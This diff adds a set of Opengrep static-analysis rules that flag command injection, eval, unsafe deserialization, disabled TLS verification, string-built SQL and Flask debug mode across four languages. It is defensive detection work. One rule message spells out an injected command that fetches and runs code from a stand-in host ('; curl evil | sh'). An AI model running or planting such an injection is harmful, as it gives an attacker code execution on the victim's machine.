@@ -1,0 +1,215 @@
+# OverWatch-authored SAST rules for Opengrep (the runner's `opengrep` engine).
+#
+# Written for OverWatch and distributed under the repository's licence (GPL-3.0). NOT
+# derived from the Semgrep registry: semgrep/semgrep-rules is under the Semgrep Rules
+# License v1.0 ("internal business purposes" only, no distribution), and the
+# opengrep/opengrep-rules fork carries the Commons Clause (no right to sell), so neither
+# may ship inside a product image. docs/SCAN_RUNNER_LICENSES.md records the review;
+# tests/test_scan_runner_image.py holds every rule here to the house shape (an
+# `overwatch.` id, a CWE, a severity, a message that says how it is exploited).
+#
+# Deliberately a short list of high-signal sinks rather than a breadth claim: each rule
+# names a dangerous call whose argument is not a constant. Breadth comes from adding
+# rules here (or mounting an operator's own rules with --opengrep-rules), never from
+# pulling a registry at scan time.
+rules:
+  # ── Python ────────────────────────────────────────────────────────────────
+  - id: overwatch.python.subprocess-shell-true
+    languages: [python]
+    severity: ERROR
+    message: >-
+      subprocess called with shell=True and a command that is not a constant. Any part of
+      the command an attacker influences is parsed by /bin/sh, so `; curl evil | sh` becomes
+      code. Pass an argument list and leave shell=False.
+    patterns:
+      - pattern: subprocess.$FUNC(..., shell=True, ...)
+      - pattern-not: subprocess.$FUNC("...", ..., shell=True, ...)
+    metadata: {cwe: "CWE-78", category: security, confidence: MEDIUM}
+
+  - id: overwatch.python.os-system
+    languages: [python]
+    severity: ERROR
+    message: >-
+      os.system / os.popen with a command that is not a constant runs it through the
+      shell: shell metacharacters in any interpolated value execute. Use subprocess with
+      an argument list.
+    patterns:
+      - pattern-either:
+          - pattern: os.system($CMD)
+          - pattern: os.popen($CMD, ...)
+      - pattern-not: os.system("...")
+      - pattern-not: os.popen("...", ...)
+    metadata: {cwe: "CWE-78", category: security, confidence: MEDIUM}
+
+  - id: overwatch.python.eval-exec
+    languages: [python]
+    severity: ERROR
+    message: >-
+      eval/exec of a value that is not a constant executes whatever Python the value
+      holds. For data, use ast.literal_eval or json.loads.
+    patterns:
+      - pattern-either:
+          - pattern: eval($X, ...)
+          - pattern: exec($X, ...)
+      - pattern-not: eval("...", ...)
+      - pattern-not: exec("...", ...)
+    metadata: {cwe: "CWE-95", category: security, confidence: MEDIUM}
+
+  - id: overwatch.python.pickle-load
+    languages: [python]
+    severity: WARNING
+    message: >-
+      Unpickling runs code chosen by whoever wrote the bytes (a pickle can call any
+      callable on load). Never unpickle data that crossed a trust boundary; use JSON.
+    pattern-either:
+      - pattern: pickle.loads(...)
+      - pattern: pickle.load(...)
+      - pattern: cPickle.loads(...)
+      - pattern: dill.loads(...)
+    metadata: {cwe: "CWE-502", category: security, confidence: MEDIUM}
+
+  - id: overwatch.python.yaml-unsafe-load
+    languages: [python]
+    severity: ERROR
+    message: >-
+      yaml.load without SafeLoader (or yaml.unsafe_load) constructs arbitrary Python
+      objects from tags in the document, which is code execution for anyone who controls
+      the YAML. Use yaml.safe_load.
+    pattern-either:
+      - pattern: yaml.unsafe_load(...)
+      - pattern: yaml.load(..., Loader=yaml.Loader, ...)
+      - pattern: yaml.load(..., Loader=yaml.UnsafeLoader, ...)
+      - pattern: yaml.load(..., Loader=yaml.FullLoader, ...)
+      - patterns:
+          - pattern: yaml.load($DOC)
+    metadata: {cwe: "CWE-502", category: security, confidence: HIGH}
+
+  - id: overwatch.python.tls-verify-disabled
+    languages: [python]
+    severity: WARNING
+    message: >-
+      TLS certificate verification is switched off, so anyone on the network path can
+      impersonate the server and read or alter the traffic, credentials included.
+    pattern-either:
+      - pattern: requests.$M(..., verify=False, ...)
+      - pattern: httpx.$M(..., verify=False, ...)
+      - pattern: ssl._create_unverified_context(...)
+    metadata: {cwe: "CWE-295", category: security, confidence: HIGH}
+
+  - id: overwatch.python.sql-string-built
+    languages: [python]
+    severity: ERROR
+    message: >-
+      A SQL statement is built by string formatting or concatenation and executed. A
+      quote in any interpolated value changes the query. Pass the values as parameters.
+    pattern-either:
+      - pattern: $CUR.execute("..." % $ARGS, ...)
+      - pattern: $CUR.execute("..." + $X, ...)
+      - pattern: $CUR.execute(f"...", ...)
+      - pattern: $CUR.execute("...".format(...), ...)
+    metadata: {cwe: "CWE-89", category: security, confidence: MEDIUM}
+
+  - id: overwatch.python.flask-debug
+    languages: [python]
+    severity: WARNING
+    message: >-
+      A Flask application run with debug=True exposes the Werkzeug debugger, an
+      interactive Python console for anyone who can reach an error page.
+    pattern: $APP.run(..., debug=True, ...)
+    metadata: {cwe: "CWE-489", category: security, confidence: MEDIUM}
+
+  # ── JavaScript / TypeScript ───────────────────────────────────────────────
+  - id: overwatch.js.child-process-exec
+    languages: [javascript, typescript]
+    severity: ERROR
+    message: >-
+      child_process.exec/execSync runs its command through a shell; a value that is not a
+      constant lets shell metacharacters execute. Use execFile/spawn with an argument list.
+    patterns:
+      - pattern-either:
+          - pattern: require('child_process').exec($CMD, ...)
+          - pattern: require('child_process').execSync($CMD, ...)
+          - pattern: $CP.exec($CMD, ...)
+          - pattern: $CP.execSync($CMD, ...)
+      - pattern-not: $CP.exec("...", ...)
+      - pattern-not: $CP.execSync("...", ...)
+      - pattern-not: $RE.exec($CMD)
+    metadata: {cwe: "CWE-78", category: security, confidence: LOW}
+
+  - id: overwatch.js.eval
+    languages: [javascript, typescript]
+    severity: ERROR
+    message: >-
+      eval / new Function of a value that is not a constant executes whatever code the
+      value holds, in this process, with its privileges.
+    patterns:
+      - pattern-either:
+          - pattern: eval($X)
+          - pattern: new Function(..., $X)
+      - pattern-not: eval("...")
+      - pattern-not: new Function(..., "...")
+    metadata: {cwe: "CWE-95", category: security, confidence: MEDIUM}
+
+  - id: overwatch.js.tls-reject-unauthorized-off
+    languages: [javascript, typescript]
+    severity: WARNING
+    message: >-
+      TLS certificate verification is switched off (rejectUnauthorized false, or
+      NODE_TLS_REJECT_UNAUTHORIZED=0 for the whole process), so any network position can
+      impersonate the server.
+    pattern-either:
+      - pattern: |
+          {..., rejectUnauthorized: false, ...}
+      - pattern: process.env.NODE_TLS_REJECT_UNAUTHORIZED = "0"
+      - pattern: process.env.NODE_TLS_REJECT_UNAUTHORIZED = 0
+    metadata: {cwe: "CWE-295", category: security, confidence: HIGH}
+
+  # ── Go ────────────────────────────────────────────────────────────────────
+  - id: overwatch.go.tls-insecure-skip-verify
+    languages: [go]
+    severity: WARNING
+    message: >-
+      InsecureSkipVerify disables certificate and hostname verification: the connection
+      is encrypted to whoever answers, which includes anyone on the path.
+    pattern: |
+      tls.Config{..., InsecureSkipVerify: true, ...}
+    metadata: {cwe: "CWE-295", category: security, confidence: HIGH}
+
+  - id: overwatch.go.exec-shell
+    languages: [go]
+    severity: ERROR
+    message: >-
+      A shell is started with a command string that is not a constant (sh -c / bash -c):
+      shell metacharacters in any interpolated value execute.
+    patterns:
+      - pattern-either:
+          - pattern: exec.Command("sh", "-c", $CMD)
+          - pattern: exec.Command("bash", "-c", $CMD)
+          - pattern: exec.Command("/bin/sh", "-c", $CMD)
+          - pattern: exec.CommandContext($CTX, "sh", "-c", $CMD)
+      - pattern-not: exec.Command("...", "-c", "...")
+      - pattern-not: exec.CommandContext($CTX, "...", "-c", "...")
+    metadata: {cwe: "CWE-78", category: security, confidence: MEDIUM}
+
+  # ── Java ──────────────────────────────────────────────────────────────────
+  - id: overwatch.java.runtime-exec
+    languages: [java]
+    severity: WARNING
+    message: >-
+      Runtime.exec with a command that is not a constant: a single-string command is split
+      on spaces by the JVM and, passed to a shell, interprets metacharacters. Use
+      ProcessBuilder with a fixed argument list.
+    patterns:
+      - pattern: Runtime.getRuntime().exec($CMD, ...)
+      - pattern-not: Runtime.getRuntime().exec("...", ...)
+    metadata: {cwe: "CWE-78", category: security, confidence: MEDIUM}
+
+  - id: overwatch.java.object-input-stream
+    languages: [java]
+    severity: ERROR
+    message: >-
+      Java deserialization with ObjectInputStream.readObject instantiates whatever class
+      the stream names; with a gadget chain on the classpath that is code execution.
+      Deserialize only trusted bytes, or use an allowlisting ObjectInputFilter.
+    pattern: (ObjectInputStream $OIS).readObject()
+    metadata: {cwe: "CWE-502", category: security, confidence: MEDIUM}
